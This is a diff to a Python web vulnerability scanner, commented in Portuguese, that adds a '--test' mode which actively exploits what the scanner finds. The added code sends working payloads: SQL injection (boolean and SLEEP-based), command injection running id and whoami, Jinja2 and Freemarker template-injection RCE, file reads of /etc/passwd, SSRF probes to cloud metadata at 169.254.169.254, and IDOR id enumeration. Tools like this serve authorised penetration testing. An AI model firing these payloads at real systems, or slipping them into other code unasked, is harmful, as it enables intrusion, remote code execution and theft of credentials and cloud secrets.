@@ -965,6 +965,236 @@ class Scanner:
         if f.get("evidence"):
             print("        " + dim("evidencia: " + _short(str(f["evidence"]), 120)))
 
+    # ---- fase --test: confirmar/explorar os achados ----
+    def verify(self):
+        if not self.findings:
+            return
+        print(bold(mag("\n[*] --test: confirmando e explorando os achados (ativo)")))
+        dispatch = {
+            "sqli": self._v_sqli, "lfi": self._v_lfi, "rce": self._v_rce,
+            "ssti": self._v_ssti, "redirect": self._v_redirect, "cors": self._v_cors,
+            "ssrf": self._v_ssrf, "exposure": self._v_exposure, "idor": self._v_idor,
+            "xss": self._v_reflect, "html-injection": self._v_reflect,
+            "secret-leak": self._v_info, "xss-dom": self._v_manual,
+            "crlf": self._v_manual, "misconfig": self._v_manual, "info-leak": self._v_exposure,
+        }
+        seen = set()
+        for f in self.findings:
+            key = (f["type"], f["matched_at"].split("?")[0], f.get("param"))
+            if key in seen:
+                continue
+            seen.add(key)
+            if f.get("template") == "dom-xss-sink":
+                fn = self._v_dom
+            else:
+                fn = dispatch.get(f["type"], self._v_manual)
+            try:
+                status, detail = fn(f)
+            except Exception as e:
+                status, detail = "ERRO", str(e)
+            f["verification"] = {"status": status, "detail": detail}
+            self._print_verify(f, status, detail)
+
+    def _print_verify(self, f, status, detail):
+        col = {"CONFIRMADO": green, "PROVAVEL": yellow, "NAO CONFIRMADO": dim,
+               "MANUAL": cyan, "INFO": blue, "ERRO": red}.get(status, dim)
+        head = "%s/%s" % (f.get("cve") or f["type"], f.get("param") or "-")
+        print("  [%s] %s  %s" % (col(status), bold(head), dim(f["matched_at"])))
+        if detail:
+            for line in str(detail).splitlines()[:6]:
+                print("        " + line)
+
+    def _v_manual(self, f):
+        return "MANUAL", "precisa validacao manual (ex: abrir no browser / contexto client-side)"
+
+    def _v_dom(self, f):
+        return "MANUAL", ("client-side (DOM): abra a pagina e controle a fonte do input. "
+                          + _short(str(f.get("evidence", "")), 100))
+
+    def _v_info(self, f):
+        return "INFO", "o proprio valor e a prova: " + _short(str(f.get("evidence", "")), 100)
+
+    def _v_reflect(self, f):
+        ip = self._ip_for(f)
+        if ip["method"] != "GET":
+            return "MANUAL", "parametro POST: reenvie o payload num form/Burp e confira no browser"
+        marker = "geasR%d" % (int(time.time()) % 100000)
+        tag = "<%s>x</%s>" % (marker, marker)
+        r = self._send_inj(ip, tag)
+        if r and not r.error and tag in r.text:
+            i = r.text.find(tag)
+            ctx = r.text[max(0, i - 30):i + len(tag) + 10].replace("\n", " ")
+            return "CONFIRMADO", "tag HTML refletida sem encode:\n        ...%s..." % ctx
+        if r and not r.error and marker in r.text:
+            return "PROVAVEL", "marcador refletido mas tags alteradas (encode parcial)"
+        return "NAO CONFIRMADO", "nao refletiu cru nesse reenvio"
+
+    def _v_sqli(self, f):
+        if "time" in f.get("template", ""):
+            ip = self._ip_for(f)
+            pay = f.get("payload", "1' AND SLEEP(5)-- -")
+            base = self._send_inj(ip, "1")
+            inj = self._send_inj(ip, pay)
+            bt = base.elapsed if base and not base.error else 0.0
+            it = inj.elapsed if inj and not inj.error else 0.0
+            if it >= 4.5 and (it - bt) >= 3.5:
+                return "CONFIRMADO", "time-based: payload %.1fs vs baseline %.1fs" % (it, bt)
+            return "NAO CONFIRMADO", "sem atraso no reenvio (%.1fs vs %.1fs)" % (it, bt)
+        # boolean differential
+        ip = self._ip_for(f)
+        orig = str(ip["params"].get(ip["param"], "1")) or "1"
+        numeric = orig.isdigit()
+        if numeric:
+            tp, fp = orig + " AND 1=1", orig + " AND 1=2"
+        else:
+            tp, fp = orig + "' AND '1'='1", orig + "' AND '1'='2"
+        rt, rf, rb = self._send_inj(ip, tp), self._send_inj(ip, fp), self._send_inj(ip, orig)
+        if not (rt and rf and not rt.error and not rf.error):
+            return "PROVAVEL", "erro SQL ja observado; nao deu p/ confirmar boolean (sem resposta)"
+        if rt.length != rf.length:
+            base_len = rb.length if (rb and not rb.error) else rt.length
+            near_true = abs(rt.length - base_len) <= abs(rf.length - base_len)
+            return "CONFIRMADO", "boolean-based: TRUE=%dB TRUE!=FALSE=%dB (orig=%dB)%s" % (
+                rt.length, rf.length, base_len, "" if near_true else " (invertido?)")
+        return "PROVAVEL", "erro SQL confirmado; boolean inconclusivo (%dB == %dB). Rode sqlmap." % (rt.length, rf.length)
+
+    def _v_lfi(self, f):
+        r = self.http.request(f["matched_at"])
+        if r and not r.error and re.search(r"root:.*:0:0:", r.text):
+            users = re.findall(r"(?m)^([a-z_][a-z0-9_\-]*):", r.text)
+            shells = [l for l in r.text.splitlines() if "root:" in l][:1]
+            return "CONFIRMADO", "/etc/passwd lido (%d contas). %s" % (len(users), shells[0] if shells else "")
+        if r and not r.error and re.search(r"for 16-bit app support|\[fonts\]", r.text):
+            return "CONFIRMADO", "win.ini lido (alvo Windows)"
+        if r and not r.error and re.search(r"[A-Za-z0-9+/]{80,}={0,2}", r.text):
+            return "CONFIRMADO", "php://filter devolveu base64 (decodifique p/ ver o fonte)"
+        return "NAO CONFIRMADO", "nao devolveu conteudo de arquivo no reenvio"
+
+    def _v_rce(self, f):
+        ip = self._ip_for(f)
+        pay = f.get("payload", ";id")
+        sep = pay.split("id")[0] if "id" in pay else (pay.split("ipconfig")[0] if "ipconfig" in pay else ";")
+        out = []
+        for cmd in ["id", "uname -a", "whoami", "hostname"]:
+            r = self._send_inj(ip, sep + cmd)
+            if not r or r.error:
+                continue
+            if cmd == "id":
+                m = re.search(r"uid=\d+\([^)]*\)[^<\n]*", r.text)
+                if m:
+                    out.append("id -> " + m.group(0).strip())
+            else:
+                # pega a diferenca aproximada: ultima linha nao-HTML curta
+                for ln in r.text.splitlines():
+                    ln = ln.strip()
+                    if ln and "<" not in ln and len(ln) < 120 and cmd.split()[0] not in ("id",):
+                        out.append("%s -> %s" % (cmd, ln))
+                        break
+        if any(o.startswith("id ->") for o in out):
+            return "CONFIRMADO", "execucao de comando confirmada:\n        " + "\n        ".join(out[:5])
+        if out:
+            return "PROVAVEL", "saida capturada:\n        " + "\n        ".join(out[:5])
+        return "NAO CONFIRMADO", "nenhuma saida de comando no reenvio"
+
+    def _v_ssti(self, f):
+        ip = self._ip_for(f)
+        # confirma com 2a expressao p/ matar falso-positivo
+        r = self._send_inj(ip, "geas{{7*917}}geas")
+        r2 = self._send_inj(ip, "geas${7*917}geas")
+        confirmed = (r and not r.error and "geas6419geas" in r.text) or \
+                    (r2 and not r2.error and "geas6419geas" in r2.text)
+        engine = "?"
+        rs = self._send_inj(ip, "geas{{7*'7'}}geas")
+        if rs and not rs.error:
+            if "geas7777777geas" in rs.text:
+                engine = "Jinja2/Python"
+            elif "geas49geas" in rs.text:
+                engine = "Twig/PHP"
+        # tenta RCE conhecido (CTF) sem destruir nada
+        rce = ""
+        probes = {
+            "Jinja2": "{{cycler.__init__.__globals__.os.popen('id').read()}}",
+            "Freemarker": "<#assign e=\"freemarker.template.utility.Execute\"?new()>${e(\"id\")}",
+        }
+        for eng, p in probes.items():
+            rr = self._send_inj(ip, p)
+            if rr and not rr.error:
+                m = re.search(r"uid=\d+\([^)]*\)", rr.text)
+                if m:
+                    rce = " | RCE via %s: %s" % (eng, m.group(0))
+                    engine = eng
+                    break
+        if confirmed or rce:
+            return "CONFIRMADO", "SSTI confirmado (7*917=6419). engine~%s%s" % (engine, rce)
+        return "PROVAVEL", "primeira deteccao nao reproduziu; teste manual do engine"
+
+    def _v_redirect(self, f):
+        r = self.http.request(f["matched_at"])
+        loc = r.headers.get("location", "") if r and not r.error else ""
+        if r and r.status in (301, 302, 303, 307, 308) and "geas-evil.example" in loc:
+            return "CONFIRMADO", "redireciona p/ externo: Location: %s" % loc
+        return "NAO CONFIRMADO", "nao redirecionou p/ dominio externo (Location: %s)" % (loc or "-")
+
+    def _v_cors(self, f):
+        r = self.http.request(self._base_url_of(f), headers={"Origin": "https://geas-evil.example"})
+        if r and not r.error:
+            acao = r.headers.get("access-control-allow-origin", "")
+            acc = r.headers.get("access-control-allow-credentials", "")
+            if "geas-evil.example" in acao:
+                extra = " + credentials" if acc.lower() == "true" else ""
+                return "CONFIRMADO", "ACAO reflete origin arbitrario%s (ACAO: %s)" % (extra, acao)
+        return "NAO CONFIRMADO", "origin nao refletido no reenvio"
+
+    def _v_ssrf(self, f):
+        ip = self._ip_for(f)
+        for probe in ["http://127.0.0.1:80/", "file:///etc/passwd", "http://169.254.169.254/latest/meta-data/"]:
+            r = self._send_inj(ip, probe)
+            if not r or r.error:
+                continue
+            if re.search(r"root:.*:0:0:", r.text):
+                return "CONFIRMADO", "file:// leu /etc/passwd via SSRF"
+            if re.search(r"ami-id|instance-id|iam/", r.text):
+                return "CONFIRMADO", "alcancou metadata cloud (169.254.169.254)"
+        return "PROVAVEL", "parametro aceita URL; valide com um listener (Burp Collaborator / seu host)"
+
+    def _v_exposure(self, f):
+        r = self.http.request(f["matched_at"])
+        if r and not r.error and r.status == 200 and r.length:
+            head = "\n        ".join(r.text.splitlines()[:5])
+            return "CONFIRMADO", "arquivo acessivel (%dB), inicio:\n        %s" % (r.length, _short(head, 300))
+        return "NAO CONFIRMADO", "nao acessivel no reenvio (HTTP %s)" % (r.status if r else "-")
+
+    def _v_idor(self, f):
+        ip = self._ip_for(f)
+        orig = str(ip["params"].get(ip["param"], ""))
+        if not orig.isdigit():
+            return "MANUAL", "id nao-numerico (UUID?): troque por de outro usuario/sessao e compare"
+        base = self._send_inj(ip, orig)
+        variants = []
+        for delta in (-1, 1, 2):
+            nid = str(int(orig) + delta)
+            r = self._send_inj(ip, nid)
+            if r and not r.error and r.status == 200 and r.length:
+                diff = (base is None or base.error or r.text != base.text)
+                variants.append("%s:HTTP200 %dB %s" % (nid, r.length, "(conteudo diferente)" if diff else "(igual)"))
+        if any("diferente" in v for v in variants):
+            return "CONFIRMADO", "ids vizinhos retornam objetos distintos (provavel IDOR):\n        " + "\n        ".join(variants)
+        if variants:
+            return "PROVAVEL", "ids vizinhos acessiveis:\n        " + "\n        ".join(variants)
+        return "NAO CONFIRMADO", "ids vizinhos nao retornaram objeto"
+
+    def _ip_for(self, f):
+        base = f["matched_at"].split("?")[0]
+        for ip in self.inj_points:
+            if ip["base"] == base and ip.get("param") == f.get("param") and ip["method"] == f.get("method", "GET"):
+                return ip
+        return {"base": base, "method": f.get("method", "GET"), "param": f.get("param") or "q",
+                "params": {(f.get("param") or "q"): "1"}}
+
+    def _base_url_of(self, f):
+        p = urllib.parse.urlparse(f["matched_at"])
+        return "%s://%s/" % (p.scheme, p.netloc)
+
     # ---- relatorio final ----
     def report(self, json_path=None):
         print()
@@ -994,8 +1224,15 @@ class Scanner:
         for s in order:
             for f in sorted(byev.get(s, []), key=lambda x: x["type"]):
                 label = f.get("cve") or f["type"]
-                print("\n  [%s] %s" % (sev(s), bold(f["name"])))
+                vtag = ""
+                if f.get("verification"):
+                    st = f["verification"]["status"]
+                    vc = {"CONFIRMADO": green, "PROVAVEL": yellow}.get(st, dim)
+                    vtag = "  " + vc("[" + st + "]")
+                print("\n  [%s] %s%s" % (sev(s), bold(f["name"]), vtag))
                 print("     tipo: %s%s" % (f["type"], ("  | " + f["cve"]) if f.get("cve") else ""))
+                if f.get("verification") and f["verification"].get("detail"):
+                    print("     teste: " + _short(f["verification"]["detail"].replace("\n", " "), 150))
                 print("     onde: " + f["matched_at"])
                 if f.get("param"):
                     print("     param: %s (%s)" % (f["param"], f.get("method", "GET")))
@@ -1092,6 +1329,8 @@ def main():
     ap.add_argument("--no-xss", action="store_true")
     ap.add_argument("--no-templates", action="store_true")
     ap.add_argument("--no-crawl", action="store_true")
+    ap.add_argument("--test", action="store_true",
+                    help="apos achar, CONFIRMA/explora cada vuln (roda id no RCE, le /etc/passwd no LFI, diff booleano no SQLi, troca id no IDOR, etc.)")
     ap.add_argument("--xss-only", action="store_true", help="so spider + modulo XSS")
     ap.add_argument("--list-templates", action="store_true", help="lista templates e sai")
     ap.add_argument("--insecure", "-k", action="store_true")
@@ -1178,6 +1417,8 @@ def main():
         if sc.do_templates:
             sc.run_idor_hints()
         sc.dirbrute()
+        if args.test:
+            sc.verify()
         sc.report(json_path=args.output)
     except KeyboardInterrupt:
         print(yellow("\n[!] Interrompido. Relatorio parcial..."))
